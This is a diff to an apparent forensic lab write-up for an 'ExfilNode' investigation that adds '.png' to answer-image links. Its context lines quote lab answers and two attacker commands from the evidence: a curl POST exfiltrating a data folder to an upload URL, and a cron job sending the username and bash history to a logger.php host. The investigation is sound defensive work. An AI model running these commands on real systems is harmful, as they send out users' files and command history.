@@ -88,7 +88,7 @@ The password was accepted at the login screen (GDM), a session for `liam` (`uid=
 ```
 2025-02-28 10:59:07
 ```
-![Answer](../imgs/ExfilNode-1)
+![Answer](../imgs/ExfilNode-1.png)
 
 ---
 
@@ -113,7 +113,7 @@ This fits the `-05:00` offset in every log timestamp, which is Eastern Standard 
 ```
 America/Toronto
 ```
-![Answer](../imgs/ExfilNode-2)
+![Answer](../imgs/ExfilNode-2.png)
 
 ---
 
@@ -154,7 +154,7 @@ The serial number identifies this specific stick, so it can be matched against t
 ```
 2651931097993496666
 ```
-![Answer](../imgs/ExfilNode-3)
+![Answer](../imgs/ExfilNode-3.png)
 
 ---
 
@@ -181,7 +181,7 @@ The whole sequence (new device, device strings, mass storage detected) happened 
 ```
 2025-02-28 10:59:25
 ```
-![Answer](../imgs/ExfilNode-4)
+![Answer](../imgs/ExfilNode-4.png)
 
 ---
 
@@ -217,7 +217,7 @@ Hiding the copy behind an alias matters for the investigation: `.bash_history` (
 ```
 cp -r \"/media/liam/46E8E28DE8E27A97/Critical Data TECH THM\" /home/liam/Documents/Data
 ```
-![Answer](../imgs/ExfilNode-5)
+![Answer](../imgs/ExfilNode-5.png)
 
 ---
 
@@ -269,7 +269,7 @@ It follows `transferfiles` directly: copy the data from the USB, then send it ou
 ```
 curl -X POST -d @/home/liam/Documents/Data http://tehc-thm.thm/upload
 ```
-![Answer](../imgs/ExfilNode-6)
+![Answer](../imgs/ExfilNode-6.png)
 
 ---
 
@@ -296,7 +296,7 @@ The last line is a manual entry that maps the exfiltration domain directly to an
 ```
 5.45.102.93
 ```
-![Answer](../imgs/ExfilNode-7)
+![Answer](../imgs/ExfilNode-7.png)
 
 ---
 
@@ -324,7 +324,7 @@ Desktop  Documents  Downloads  Music  Pictures  Public  Templates  Videos  mth  
 ```
 /home/liam
 ```
-![Answer](../imgs/ExfilNode-8)
+![Answer](../imgs/ExfilNode-8.png)
 
 ---
 
@@ -356,7 +356,7 @@ It is a payment request from Liam to **Henry**, the external entity helping him,
 ```
 10000
 ```
-![Answer](../imgs/ExfilNode-9)
+![Answer](../imgs/ExfilNode-9.png)
 
 ---
 
@@ -382,7 +382,7 @@ The drive was connected from `10:59:25` to `11:44:00`, about **44 minutes 35 sec
 ```
 2025-02-28 11:44:00
 ```
-![Answer](../imgs/ExfilNode-10)
+![Answer](../imgs/ExfilNode-10.png)
 
 ---
 
@@ -412,7 +412,7 @@ The one that matters is the folder inside `Public`: it is the one that contains 
 ```
 /home/liam/Public
 ```
-![Answer](../imgs/ExfilNode-11)
+![Answer](../imgs/ExfilNode-11.png)
 
 ---
 
@@ -453,7 +453,7 @@ Converted to local time (UTC−5), the files were created at `11:36:09` and thei
 ```
 file3.txt,file7.txt
 ```
-![Answer](../imgs/ExfilNode-12)
+![Answer](../imgs/ExfilNode-12.png)
 
 ---
 
@@ -493,7 +493,7 @@ The login used **Liam's own password**, from an IP address that appears nowhere 
 ```
 94.102.51.15
 ```
-![Answer](../imgs/ExfilNode-13)
+![Answer](../imgs/ExfilNode-13.png)
 
 ---
 
@@ -530,7 +530,7 @@ Every half hour the job sends Liam's username and his **five most recent command
 ```
 */30 * * * * curl -s -X POST -d "$(whoami):$(tail -n 5 ~/.bash_history)" http://192.168.1.23/logger.php
 ```
-![Answer](../imgs/ExfilNode-14)
+![Answer](../imgs/ExfilNode-14.png)
 
 ---
 
